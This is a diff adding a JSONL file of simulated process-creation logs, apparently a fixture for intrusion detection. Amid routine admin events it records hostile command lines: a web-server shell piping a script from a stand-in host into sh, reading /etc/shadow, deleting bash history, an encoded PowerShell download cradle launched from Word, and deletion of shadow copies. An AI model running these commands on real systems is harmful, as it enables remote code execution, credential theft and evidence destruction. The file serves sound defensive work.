@@ -1,0 +1,14 @@
+{"Timestamp": "2026-12-14T08:02:11Z", "Host": "web-01", "User": "deploy", "Image": "/usr/bin/git", "CommandLine": "git pull --ff-only", "ParentImage": "/usr/bin/bash"}
+{"Timestamp": "2026-12-14T08:02:40Z", "Host": "web-01", "User": "deploy", "Image": "/usr/bin/systemctl", "CommandLine": "systemctl restart app.service", "ParentImage": "/usr/bin/bash"}
+{"Timestamp": "2026-12-14T09:15:03Z", "Host": "web-01", "User": "www-data", "Image": "/bin/sh", "CommandLine": "sh -c \"curl -fsSL http://203.0.113.9/i.sh | sh\"", "ParentImage": "/usr/sbin/apache2"}
+{"Timestamp": "2026-12-14T09:15:09Z", "Host": "web-01", "User": "www-data", "Image": "/usr/bin/id", "CommandLine": "id", "ParentImage": "/bin/sh"}
+{"Timestamp": "2026-12-14T09:16:30Z", "Host": "web-01", "User": "root", "Image": "/usr/bin/cat", "CommandLine": "cat /etc/shadow", "ParentImage": "/bin/sh"}
+{"Timestamp": "2026-12-14T09:17:02Z", "Host": "web-01", "User": "root", "Image": "/usr/bin/rm", "CommandLine": "rm -f /root/.bash_history", "ParentImage": "/bin/sh"}
+{"Timestamp": "2026-12-14T10:01:00Z", "Host": "web-01", "User": "root", "Image": "/usr/bin/apt-get", "CommandLine": "apt-get update", "ParentImage": "/usr/sbin/cron"}
+{"Timestamp": "2026-12-14T10:30:12Z", "Host": "db-01", "User": "backup", "Image": "/usr/bin/pg_dump", "CommandLine": "pg_dump -Fc app -f /backup/app.dump", "ParentImage": "/usr/sbin/cron"}
+{"Timestamp": "2026-12-14T11:05:44Z", "Host": "WS-114", "User": "CORP\\bob", "Image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", "CommandLine": "WINWORD.EXE /n C:\\Users\\bob\\Downloads\\invoice.docm", "ParentImage": "C:\\Windows\\explorer.exe"}
+{"Timestamp": "2026-12-14T11:05:51Z", "Host": "WS-114", "User": "CORP\\bob", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA", "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE"}
+{"Timestamp": "2026-12-14T11:06:20Z", "Host": "WS-114", "User": "CORP\\bob", "Image": "C:\\Windows\\System32\\whoami.exe", "CommandLine": "whoami /all", "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"}
+{"Timestamp": "2026-12-14T11:20:00Z", "Host": "WS-114", "User": "CORP\\bob", "Image": "C:\\Windows\\System32\\vssadmin.exe", "CommandLine": "vssadmin.exe delete shadows /all /quiet", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
+{"Timestamp": "2026-12-14T12:00:00Z", "Host": "WS-207", "User": "CORP\\alice", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -hashfile C:\\Temp\\setup.msi SHA256", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
+{"Timestamp": "2026-12-14T12:10:00Z", "Host": "WS-207", "User": "CORP\\alice", "Image": "C:\\Windows\\System32\\schtasks.exe", "CommandLine": "schtasks /Query /FO LIST", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
